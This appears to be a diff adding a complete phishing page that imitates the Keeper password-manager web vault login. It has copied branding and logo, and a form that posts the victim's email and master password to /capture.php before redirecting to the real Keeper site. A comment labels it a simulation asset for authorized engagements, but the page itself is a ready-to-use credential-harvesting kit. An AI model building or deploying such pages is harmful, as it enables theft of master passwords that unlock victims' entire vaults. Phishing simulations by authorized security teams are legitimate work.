@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<!-- Pretext simulation asset — authorized engagements only. Self-contained, no external assets. -->
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex,nofollow">
+<title>Keeper® Web Vault</title>
+<style>
+  :root { --kp:#ffd200; --kp-dark:#e6bd00; --ink:#1b1b2b; --muted:#8a8a9a; --line:#3a3a52; --bg:#17172a; --panel:#1f1f38; }
+  * { box-sizing:border-box; }
+  body { margin:0; background:var(--bg); color:#e8e8f0; font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif; }
+  .wrap { max-width:400px; margin:56px auto; padding:0 16px; }
+  .brand { text-align:center; margin-bottom:24px; display:flex; align-items:center; justify-content:center; gap:10px; }
+  .brand svg { width:36px; height:36px; }
+  .brand span { font-size:24px; font-weight:700; color:#fff; }
+  .card { background:var(--panel); border:1px solid var(--line); border-radius:12px; padding:30px 28px; box-shadow:0 8px 24px rgba(0,0,0,.35); }
+  h1 { font-size:19px; margin:0 0 6px; text-align:center; color:#fff; }
+  .sub { font-size:13px; color:var(--muted); text-align:center; margin:0 0 24px; }
+  label { display:block; font-size:13px; font-weight:600; margin:0 0 6px; color:#c6c6d6; }
+  input.fld { width:100%; padding:11px 13px; border:1px solid var(--line); border-radius:8px; font-size:15px; margin-bottom:16px; background:#14142a; color:#fff; }
+  input.fld:focus { outline:none; border-color:var(--kp); box-shadow:0 0 0 2px rgba(255,210,0,.25); }
+  button { width:100%; padding:12px; background:var(--kp); color:#1b1b2b; border:none; border-radius:8px; font-size:15px; font-weight:700; cursor:pointer; }
+  button:hover { background:var(--kp-dark); }
+  .links { text-align:center; margin-top:18px; font-size:13px; }
+  .links a { color:var(--kp); text-decoration:none; }
+</style>
+</head>
+<body>
+  <div class="wrap">
+    <div class="brand">
+      <svg viewBox="0 0 48 48" fill="none"><rect width="48" height="48" rx="11" fill="#ffd200"/><path d="M19 12h5v9.5l8.5-9.5h6.2l-9 9.8 9.4 14.2h-6.4l-6.7-10.4L24 28v8h-5V12z" fill="#1b1b2b"/></svg>
+      <span>Keeper<sup style="font-size:11px;">®</sup></span>
+    </div>
+    <div class="card">
+      <h1>Log In</h1>
+      <p class="sub">Access your encrypted vault</p>
+      <form method="POST" action="/capture.php">
+        <input type="hidden" name="_redirect" value="https://keepersecurity.com/vault/">
+        <label for="email">Email Address</label>
+        <input class="fld" type="email" id="email" name="username" autocomplete="username" required>
+        <label for="pass">Master Password</label>
+        <input class="fld" type="password" id="pass" name="password" autocomplete="current-password" required>
+        <button type="submit">Login</button>
+      </form>
+      <div class="links"><a href="#">Forgot Master Password?</a></div>
+    </div>
+  </div>
+</body>
+</html>
